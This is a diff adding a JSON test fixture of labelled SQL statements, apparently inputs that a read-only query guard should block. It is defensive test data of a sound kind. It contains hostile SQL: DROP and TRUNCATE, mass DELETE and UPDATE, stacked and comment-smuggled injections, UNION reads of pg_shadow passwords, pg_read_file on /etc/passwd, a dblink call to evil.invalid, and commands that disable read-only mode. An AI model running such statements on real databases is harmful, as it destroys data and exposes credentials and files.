@@ -1,0 +1,194 @@
+[
+  { "id": "ddl-01", "category": "ddl", "sql": "DROP TABLE accounts" },
+  { "id": "ddl-02", "category": "ddl", "sql": "DROP VIEW analytics.accounts CASCADE" },
+  {
+    "id": "ddl-03",
+    "category": "ddl",
+    "sql": "CREATE TABLE loot AS SELECT * FROM analytics.accounts"
+  },
+  { "id": "ddl-04", "category": "ddl", "sql": "ALTER TABLE accounts ADD COLUMN pwned text" },
+  { "id": "ddl-05", "category": "ddl", "sql": "TRUNCATE accounts, tickets" },
+  { "id": "ddl-06", "category": "ddl", "sql": "CREATE TEMP TABLE scratch (x int)" },
+  {
+    "id": "ddl-07",
+    "category": "ddl",
+    "sql": "GRANT ALL ON ALL TABLES IN SCHEMA public TO churn_ro"
+  },
+  {
+    "id": "ddl-08",
+    "category": "ddl",
+    "sql": "CREATE FUNCTION f() RETURNS int AS 'SELECT 1' LANGUAGE sql"
+  },
+  { "id": "dml-01", "category": "dml", "sql": "DELETE FROM accounts" },
+  { "id": "dml-02", "category": "dml", "sql": "UPDATE accounts SET mrr_cents = 0" },
+  {
+    "id": "dml-03",
+    "category": "dml",
+    "sql": "INSERT INTO accounts (id, name) VALUES (99999, 'x')"
+  },
+  {
+    "id": "dml-04",
+    "category": "dml",
+    "sql": "UPDATE analytics.accounts SET plan = 'scale' WHERE id = 1"
+  },
+  {
+    "id": "dml-05",
+    "category": "dml",
+    "sql": "INSERT INTO query_log (tool, verdict) VALUES ('x', 'allowed')"
+  },
+  { "id": "dml-06", "category": "dml", "sql": "COPY accounts TO '/tmp/accounts.csv'" },
+  { "id": "stk-01", "category": "stacked", "sql": "SELECT 1; DROP TABLE accounts" },
+  {
+    "id": "stk-02",
+    "category": "stacked",
+    "sql": "SELECT count(*) FROM analytics.accounts; DELETE FROM tickets"
+  },
+  {
+    "id": "stk-03",
+    "category": "stacked",
+    "sql": "SELECT id FROM analytics.accounts LIMIT 1; UPDATE accounts SET plan = 'starter'"
+  },
+  { "id": "stk-04", "category": "stacked", "sql": "SELECT 1; SELECT 2" },
+  { "id": "stk-05", "category": "stacked", "sql": "SET ROLE churn; SELECT * FROM account_truth" },
+  {
+    "id": "uni-01",
+    "category": "union_exfil",
+    "sql": "SELECT name FROM analytics.accounts UNION SELECT signal FROM account_truth"
+  },
+  {
+    "id": "uni-02",
+    "category": "union_exfil",
+    "sql": "SELECT subject FROM analytics.tickets UNION ALL SELECT theme FROM ticket_truth"
+  },
+  {
+    "id": "uni-03",
+    "category": "union_exfil",
+    "sql": "SELECT name FROM analytics.accounts UNION SELECT usename FROM pg_user"
+  },
+  {
+    "id": "uni-04",
+    "category": "union_exfil",
+    "sql": "SELECT id::text FROM analytics.accounts UNION SELECT query_text FROM query_embeddings"
+  },
+  {
+    "id": "uni-05",
+    "category": "union_exfil",
+    "sql": "SELECT name FROM analytics.accounts UNION SELECT passwd FROM pg_shadow"
+  },
+  { "id": "cat-01", "category": "catalog", "sql": "SELECT * FROM pg_catalog.pg_tables" },
+  {
+    "id": "cat-02",
+    "category": "catalog",
+    "sql": "SELECT table_name FROM information_schema.tables"
+  },
+  { "id": "cat-03", "category": "catalog", "sql": "SELECT rolname, rolsuper FROM pg_roles" },
+  { "id": "cat-04", "category": "catalog", "sql": "SELECT * FROM pg_settings" },
+  { "id": "cat-05", "category": "catalog", "sql": "SELECT current_user, version()" },
+  {
+    "id": "cat-06",
+    "category": "catalog",
+    "sql": "SELECT * FROM analytics.accounts WHERE id IN (SELECT oid FROM pg_class)"
+  },
+  { "id": "slp-01", "category": "pg_sleep", "sql": "SELECT pg_sleep(30)" },
+  {
+    "id": "slp-02",
+    "category": "pg_sleep",
+    "sql": "SELECT id FROM analytics.accounts WHERE pg_sleep(5) IS NULL"
+  },
+  {
+    "id": "slp-03",
+    "category": "pg_sleep",
+    "sql": "SELECT count(*) FROM generate_series(1, 100000000)"
+  },
+  { "id": "slp-04", "category": "pg_sleep", "sql": "SELECT pg_catalog.pg_sleep(10)" },
+  {
+    "id": "cte-01",
+    "category": "cte_write",
+    "sql": "WITH gone AS (DELETE FROM accounts RETURNING id) SELECT count(*) FROM gone"
+  },
+  {
+    "id": "cte-02",
+    "category": "cte_write",
+    "sql": "WITH x AS (UPDATE accounts SET mrr_cents = 0 RETURNING id) SELECT * FROM x"
+  },
+  {
+    "id": "cte-03",
+    "category": "cte_write",
+    "sql": "WITH y AS (INSERT INTO tickets (account_id, subject, body) VALUES (1, 'a', 'b') RETURNING id) SELECT * FROM y"
+  },
+  {
+    "id": "cfg-01",
+    "category": "set_config",
+    "sql": "SELECT set_config('default_transaction_read_only', 'off', false)"
+  },
+  {
+    "id": "cfg-02",
+    "category": "set_config",
+    "sql": "SELECT set_config('statement_timeout', '0', true), count(*) FROM analytics.accounts"
+  },
+  { "id": "cfg-03", "category": "set_config", "sql": "SET default_transaction_read_only = off" },
+  { "id": "cfg-04", "category": "set_config", "sql": "SELECT current_setting('data_directory')" },
+  {
+    "id": "cmt-01",
+    "category": "comment_smuggling",
+    "sql": "SELECT 1 -- harmless\n; DROP TABLE accounts"
+  },
+  {
+    "id": "cmt-02",
+    "category": "comment_smuggling",
+    "sql": "SELECT/**/*/**/FROM/**/account_truth"
+  },
+  {
+    "id": "cmt-03",
+    "category": "comment_smuggling",
+    "sql": "/* analytics.accounts */ SELECT * FROM public.accounts"
+  },
+  {
+    "id": "cmt-04",
+    "category": "comment_smuggling",
+    "sql": "SELECT * FROM analytics.accounts; /* then */ DELETE FROM accounts"
+  },
+  {
+    "id": "cmt-05",
+    "category": "comment_smuggling",
+    "sql": "SELECT * FROM analytics.\"accounts\" UNION SELECT * FROM \"public\".\"accounts\" -- quoted"
+  },
+  { "id": "bas-01", "category": "base_table", "sql": "SELECT * FROM accounts" },
+  {
+    "id": "bas-02",
+    "category": "base_table",
+    "sql": "SELECT * FROM public.tickets WHERE account_id = 1"
+  },
+  {
+    "id": "bas-03",
+    "category": "base_table",
+    "sql": "SELECT * FROM ticket_truth WHERE poison_kind IS NOT NULL"
+  },
+  {
+    "id": "bas-04",
+    "category": "base_table",
+    "sql": "SELECT a.name, t.signal FROM analytics.accounts a JOIN account_truth t ON t.account_id = a.id"
+  },
+  { "id": "fil-01", "category": "file_access", "sql": "SELECT pg_read_file('/etc/passwd')" },
+  { "id": "fil-02", "category": "file_access", "sql": "SELECT lo_import('/etc/passwd')" },
+  {
+    "id": "fil-03",
+    "category": "file_access",
+    "sql": "SELECT * FROM dblink('host=evil.invalid', 'SELECT 1') AS t(x int)"
+  },
+  { "id": "lck-01", "category": "locking", "sql": "SELECT * FROM analytics.accounts FOR UPDATE" },
+  { "id": "lck-02", "category": "locking", "sql": "LOCK TABLE accounts IN ACCESS EXCLUSIVE MODE" },
+  {
+    "id": "int-01",
+    "category": "select_into",
+    "sql": "SELECT * INTO stolen FROM analytics.accounts"
+  },
+  { "id": "mis-01", "category": "misc", "sql": "DO $$ BEGIN DELETE FROM accounts; END $$" },
+  { "id": "mis-02", "category": "misc", "sql": "EXPLAIN ANALYZE DELETE FROM accounts" },
+  { "id": "mis-03", "category": "misc", "sql": "SELECT txid_current()" },
+  {
+    "id": "mis-04",
+    "category": "misc",
+    "sql": "SELECT pg_terminate_backend(pid) FROM pg_stat_activity"
+  }
+]
